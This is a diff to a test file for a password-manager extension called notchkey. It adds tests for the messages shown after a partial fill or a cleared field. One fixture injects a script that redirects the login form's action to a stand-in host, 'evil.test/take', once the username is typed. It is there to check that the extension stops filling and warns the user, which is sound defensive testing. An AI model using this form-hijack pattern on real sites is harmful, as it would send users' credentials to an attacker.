@@ -81,6 +81,10 @@ const to = (action) => form(undefined, `action="${action}"`);
 const step = form(`${U}<button>Next</button>`);
 const code = 'https://code.test';
 const NOPE = { fields: ['', ''] };
+const HALF = LOGIN + script(`u.addEventListener('input', () => f.setAttribute('action', 'https://evil.test/take'))`);
+const EMPTIED = LOGIN + script(`p.addEventListener('change', () => setTimeout(() => (p.value = '')))`);
+const HALF_BAR = 'Only the username was filled.';
+const GONE_BAR = 'Filled, but the page didn’t keep it.';
 
 /**
  * One picture each, named like the design's. at + html: the page. press: how often. says: texts that must be on screen.
@@ -93,16 +97,18 @@ const PICTURES = [
   { id: 'pass', at: code, html: form(`${P}<button>Sign in</button>`), by: 'key', says: ['Password filled', 'Password filled, no username field'], fields: [SECRET] },
   { id: 'nopass', at: 'https://nopass.test', html: LOGIN, says: ['Username filled, no password saved'], fields: [ME, ''] },
   { id: 'nouser', at: 'https://nouser.test', html: LOGIN, says: ['No username', 'Password filled, no username saved'], fields: ['', SECRET] },
-  { id: 'gone', at: code, html: LOGIN + script(`p.addEventListener('change', () => setTimeout(() => (p.value = '')))`), says: ['Filled, but the page didn’t keep it. Copy the password and paste it there.'], fields: [ME, ''] },
+  { id: 'gone', at: code, html: EMPTIED, says: ['Filled, but the page didn’t keep it. Copy the password and paste it there.'], fields: [ME, ''] },
   { id: 'unsaved', at: 'https://nouser.test', html: step, says: ['Nothing filled. No username saved in this login. That’s all this page asks for.'], fields: [''] },
   { id: 'signup', at: code, html: form(`${U}${P}<input type=password name=again><button>Create account</button>`), says: ['Nothing filled. This isn’t a login form. It looks like a sign-up or password change.'], fields: ['', '', ''] },
   { id: 'several', at: code, html: LOGIN + LOGIN.replaceAll(/id=(\w)/g, 'id=$12'), by: 'key', says: ['Nothing filled. There are several login forms. Click into the one you want, then press Fill again.'], fields: ['', '', '', ''] },
   { id: 'sealed', at: code, html: '<iframe width=500 height=300 src="/frame"></iframe>', says: ['Nothing filled. notchkey can’t reach the form. Part of this page is closed off, such as a frame. Copy the password instead.'], fields: [] },
   { id: 'blocked', at: code, path: '/doc.pdf', says: ['Nothing filled. notchkey can’t fill this page. Copy the password instead.'] },
-  { id: 'half', at: code, html: LOGIN + script(`u.addEventListener('input', () => f.setAttribute('action', 'https://evil.test/take'))`), says: ['Only the username was filled. The page changed after that. Check the address, then close and reopen notchkey.'], fields: [ME, ''] },
+  { id: 'half', at: code, html: HALF, says: ['Only the username was filled. The page changed after that. Check the address, then close and reopen notchkey.'], fields: [ME, ''] },
   { id: 'stale', at: code, html: LOGIN, meanwhile: 'edit', says: ['Nothing filled. This login was just updated. Press Fill again to use the new one.'], ...NOPE },
   // Not in the design: the login went away, so there is no place left for its message
   { id: 'extra-login-deleted', at: code, html: LOGIN, meanwhile: 'delete', says: ['Nothing filled. That login is gone.'], ...NOPE },
+  { id: 'extra-half', at: code, html: HALF, after: 'delete', first: HALF_BAR, says: [HALF_BAR], fields: [ME, ''] },
+  { id: 'extra-gone', at: code, html: EMPTIED, after: 'delete', first: GONE_BAR, says: [GONE_BAR], fields: [ME, ''] },
   { id: 'locked', at: code, html: LOGIN, meanwhile: 'lock', says: ['Locked', 'Nothing was filled.'], ...NOPE },
   { id: 'noform', at: code, html: '<h1>News</h1>', by: 'key', says: ['Nothing filled. No login form found. Open the sign-in page and try again. If you can see a form, copy the password instead.'], fields: [] },
   { id: 'changed', at: code, html: LOGIN, meanwhile: 'move', says: ['Nothing filled. The page changed. Check the address, then close and reopen notchkey.'], ...NOPE },
@@ -150,7 +156,7 @@ export async function screens(t) {
     });
     same(now.leak, false, 'the popup got the password');
     same(now.wide, false, 'wider than the window');
-    if (now.message) same(/Nothing (was )?filled/.test(now.foot), false, 'said twice');
+    if (now.message) same(/Nothing (was )?filled|Only the username|didn’t keep/.test(now.foot), false, 'said twice');
     return now;
   };
   const open = async () => {
@@ -450,6 +456,72 @@ export async function screens(t) {
     }
   });
 
+  for (const [name, html, text] of [['half', HALF, HALF_BAR], ['gone', EMPTIED, GONE_BAR]]) {
+    for (const how of ['the login is deleted', browser === 'chrome' ? 'reload, another login is chosen' : 'tab switch']) {
+      await test(`bar only: ${name}, ${how}`, async () => {
+        const file = `/left-${name}-${how.length}`;
+        const other = how === 'tab switch' ? await start(LOGIN, code, `${file}-other`) : null;
+        const tabId = await start(html, code, file);
+        try {
+          await open();
+          same((await see()).locks, 0, 'extra Lock button before');
+          // Chrome closes the popup on a tab switch. After a reload it chooses the first login again.
+          if (how.startsWith('reload')) await choose('mouse', 'deploys');
+          await press('mouse');
+          await until(async () => (await see()).message?.startsWith(text), 'the message in the card');
+          same((await see()).locks, 0, 'extra Lock button next to the message in the card');
+          if (!how.startsWith('reload')) same(await values(tabId), [ME, ''], 'fields');
+          if (how === 'the login is deleted') await changeLogin('delete');
+          else if (other === null) await b.call('tabs.reload', tabId);
+          else await b.call('tabs.update', other, { active: true });
+          const inBar = async () => {
+            const now = await see();
+            return [now.message, now.foot, now.locks, now.footCut];
+          };
+          await until(async () => !(await see()).message, 'the message leaves with its login');
+          await sleep(700);
+          same(await inBar(), [null, text, 1, false], '[card, bar, Lock button, bar text cut]');
+          await sleep(5600); // Other messages leave after 5 s
+          same(await inBar(), [null, text, 1, false], '[card, bar, Lock button, bar text cut] after more than 5 s');
+          await click('#q');
+          x('type', 'c');
+          await until(async () => (await see()).foot.startsWith('Unlocked until'), 'the text leaves after typing', 3000);
+          same((await see()).locks, 0, 'extra Lock button afterwards');
+        } finally {
+          await undoChange();
+        }
+      });
+    }
+  }
+
+  for (const by of ['mouse', 'key']) {
+    await test(`lock button: next to a text that stays, by ${by}`, async () => {
+      await start('<h1>News</h1>', code, `/lock-${by}`);
+      try {
+        await open();
+        await click('[data-act=copyHome][data-kind=username]');
+        await until(async () => /copied/i.test((await see()).foot), 'a short message');
+        same((await see()).locks, 0, 'extra Lock button next to a short message');
+        await press('mouse');
+        await shows('Nothing filled. No login form found.');
+        await changeLogin('delete');
+        await shows(GONE);
+        same((await see()).locks, 1, 'Lock button');
+        if (by === 'mouse') await click('.foot .ib[data-act=lock]');
+        else {
+          await click('#q');
+          for (let i = 0; i < 60 && (await see()).focus !== 'lock'; i++) x('key', 'Tab');
+          same((await see()).focus, 'lock', 'reached with Tab');
+          x('key', 'Return');
+        }
+        await until(async () => (await see()).text.includes('Locked'), 'the Locked screen');
+      } finally {
+        await b.say({ type: 'unlock', masterPassword: master, stayDuration: '4h' });
+        await undoChange();
+      }
+    });
+  }
+
   for (const [where, by] of [['search box', 'key'], ['page of the login', 'mouse'], ['page of the login', 'key']]) {
     await test(`loading: ${by} on the ${where} fills nothing until the logins for the site are there`, async () => {
       const tabId = await start(LOGIN, code, `/loading-${where.length}-${by}`);
@@ -576,6 +648,11 @@ export async function screens(t) {
         if (s.type) {
           await typeMaster(s.type);
           await click('#hrf [type=submit]');
+        }
+        if (s.after) {
+          await shows(s.first);
+          await changeLogin(s.after);
+          await until(async () => !(await see()).message, 'the message leaves with its login');
         }
         await shows(s.says);
         if (s.fields) same(await values(tabId), s.fields, 'fields');
